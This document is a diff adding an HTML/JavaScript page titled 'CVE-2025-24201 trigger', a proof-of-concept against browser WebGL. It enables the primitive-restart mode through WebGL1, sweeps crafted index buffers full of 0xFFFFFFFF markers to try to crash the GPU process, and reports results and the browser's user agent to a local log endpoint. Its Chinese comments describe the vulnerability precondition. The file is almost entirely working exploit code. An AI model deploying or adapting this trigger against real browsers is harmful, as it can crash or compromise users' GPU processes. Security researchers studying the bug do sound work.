@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>prim restart trigger</title>
+<style>
+body{margin:0;padding:12px;font:12px/1.6 ui-monospace,Menlo,monospace;background:#0b0d10;color:#d6dae0}
+.big{font-size:17px;font-weight:700;margin-bottom:8px}
+.ok{color:#4ade80}.warn{color:#fbbf24}.err{color:#f87171}.dim{color:#6b7280}.hl{color:#93c5fd}
+.box{background:#14181d;border:1px solid #232a32;border-radius:8px;padding:10px;margin-bottom:10px;white-space:pre-wrap;word-break:break-all}
+</style></head>
+<body>
+<div class="box"><div class="big">CVE-2025-24201 trigger</div><div class="dim" id="env"></div></div>
+<div class="box" id="out">running...</div>
+<script>
+(function(){
+'use strict';
+var out=document.getElementById('out'), env=document.getElementById('env');
+var L=[];
+function say(s,c){L.push([s,c||'dim']); if(L.length>80)L.shift(); out.innerHTML='';
+  L.forEach(function(x){var d=document.createElement('div'); d.className=x[1]; d.textContent=x[0]; out.appendChild(d);});}
+function rep(k,v){try{var x=new XMLHttpRequest();
+  x.open('GET','/log.html?id='+encodeURIComponent(k)+'&text='+encodeURIComponent(String(v).slice(0,900)),true); x.send(null);}catch(e){}}
+function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
+
+var PRIM_RESTART = 0x8D69;
+env.textContent=navigator.userAgent.slice(0,80);
+rep('T-env','UA='+navigator.userAgent.slice(0,80));
+
+var lostCount=0;
+
+function mkCtx(){
+  var c=document.createElement('canvas');
+  c.width=64; c.height=64;
+  var g=c.getContext('webgl',{antialias:false,preserveDrawingBuffer:true});
+  if(g){
+    c.addEventListener('webglcontextlost', function(e){
+      e.preventDefault();
+      lostCount++;
+      say('*** webglcontextlost #'+lostCount+' —— GPU 进程可能崩了 ***','ok');
+      rep('T-LOST','#'+lostCount);
+    }, false);
+  }
+  return g;
+}
+
+function buildProgram(g){
+  var vsrc='attribute vec2 p; void main(){ gl_Position=vec4(p,0.0,1.0); }';
+  var fsrc='void main(){ gl_FragColor=vec4(1.0,0.0,0.0,1.0); }';
+  function sh(t,s){ var o=g.createShader(t); g.shaderSource(o,s); g.compileShader(o);
+    if(!g.getShaderParameter(o,g.COMPILE_STATUS)) say('shader err: '+g.getShaderInfoLog(o),'err'); return o; }
+  var p=g.createProgram();
+  g.attachShader(p,sh(g.VERTEX_SHADER,vsrc));
+  g.attachShader(p,sh(g.FRAGMENT_SHADER,fsrc));
+  g.linkProgram(p);
+  if(!g.getProgramParameter(p,g.LINK_STATUS)){ say('link err','err'); return null; }
+  return p;
+}
+
+/* 一组参数：nVerts 个顶点，index buffer 里在第 b 个位置插 restart marker，
+   total count = count，要求 count % 3 == b % 3 */
+function attempt(g, nVerts, b, count, tag){
+  var prog=buildProgram(g);
+  if(!prog) return;
+  g.useProgram(prog);
+
+  /* vertex buffer */
+  var vb=g.createBuffer();
+  g.bindBuffer(g.ARRAY_BUFFER, vb);
+  var verts=new Float32Array(nVerts*2);
+  for(var i=0;i<nVerts;i++){ verts[i*2]= (i%2)?1:-1; verts[i*2+1]=(i%3)*0.5-0.5; }
+  g.bufferData(g.ARRAY_BUFFER, verts, g.STATIC_DRAW);
+  var loc=g.getAttribLocation(prog,'p');
+  g.enableVertexAttribArray(loc);
+  g.vertexAttribPointer(loc,2,g.FLOAT,false,0,0);
+
+  /* index buffer：前 b 个普通索引，然后一个 restart marker，再补到 count */
+  var idx=new Uint32Array(count);
+  for(var j=0;j<count;j++) idx[j]=0xFFFFFFFF;
+  for(var k=0;k<b && k<count;k++) idx[k]=k % nVerts;
+  /* 剩下的填成合法索引（避免全 restart） */
+  for(var m=b+1;m<count;m++) idx[m]=m % nVerts;
+
+  var ib=g.createBuffer();
+  g.bindBuffer(g.ELEMENT_ARRAY_BUFFER, ib);
+  g.bufferData(g.ELEMENT_ARRAY_BUFFER, idx, g.STATIC_DRAW);
+
+  while(g.getError()!==0){}
+  g.enable(PRIM_RESTART);
+  var e1=g.getError();
+  g.drawElements(g.TRIANGLES, count, g.UNSIGNED_INT, 0);
+  g.finish();
+  var e2=g.getError();
+  say(tag+' nVerts='+nVerts+' b='+b+' count='+count+
+      ' (count%3='+(count%3)+', b%3='+(b%3)+')'+
+      ' enableErr='+(e1===0?'0':('0x'+e1.toString(16)))+
+      ' drawErr='+(e2===0?'0':('0x'+e2.toString(16))),
+      (e1===0?'ok':'warn'));
+  rep('T-'+tag,'nVerts='+nVerts+' b='+b+' count='+count+' e1=0x'+e1.toString(16)+' e2=0x'+e2.toString(16));
+}
+
+async function run(){
+  say('=== CVE-2025-24201 trigger ===','hl');
+
+  var g=mkCtx();
+  if(!g){ say('webgl1 NULL','err'); rep('T-err','no ctx'); return; }
+  var dbg=g.getExtension('WEBGL_debug_renderer_info');
+  say('renderer: '+(dbg?String(g.getParameter(dbg.UNMASKED_RENDERER_WEBGL)).slice(0,60):'n/a'),'ok');
+  say('MAX_ELEMENTS_INDICES='+g.getParameter(g.MAX_ELEMENTS_INDICES));
+
+  /* 先确认 enable 被接受 */
+  while(g.getError()!==0){}
+  g.enable(PRIM_RESTART);
+  var e=g.getError();
+  if(e!==0){
+    say('g.enable(0x8D69) -> 0x'+e.toString(16)+' 前端拒绝了，这条路在本机不成立','err');
+    rep('T-gate','rejected 0x'+e.toString(16));
+    return;
+  }
+  say('g.enable(0x8D69) -> ACCEPTED（漏洞前提成立）','ok');
+  rep('T-gate','accepted');
+
+  /* 扫一批 (b, count) 组合：count % 3 == b % 3 才满足 issue 里的条件 */
+  var combos=[];
+  for(var b=0;b<3;b++){
+    for(var base=0;base<8;base++){
+      var count = base*3 + b;   /* 保证 count%3 == b%3 */
+      if(count<3) continue;
+      combos.push([b,count]);
+    }
+  }
+  say('testing '+combos.length+' (b,count) combos ...');
+
+  var i=0;
+  for(; i<combos.length; i++){
+    var b=combos[i][0], count=combos[i][1];
+    try{
+      attempt(g, 6, b, count, 'c'+i);
+    }catch(ex){
+      say('c'+i+' threw '+ex.message,'err');
+    }
+    if(g.isContextLost && g.isContextLost()){
+      say('context lost at combo '+i,'ok');
+      break;
+    }
+    if(i%4===3) await sleep(60);
+  }
+
+  say('');
+  say('done, contextLosts='+lostCount, lostCount>0?'ok':'warn');
+  rep('T-done','losts='+lostCount);
+}
+
+setTimeout(run, 700);
+})();
+</script>
+</body>
+</html>
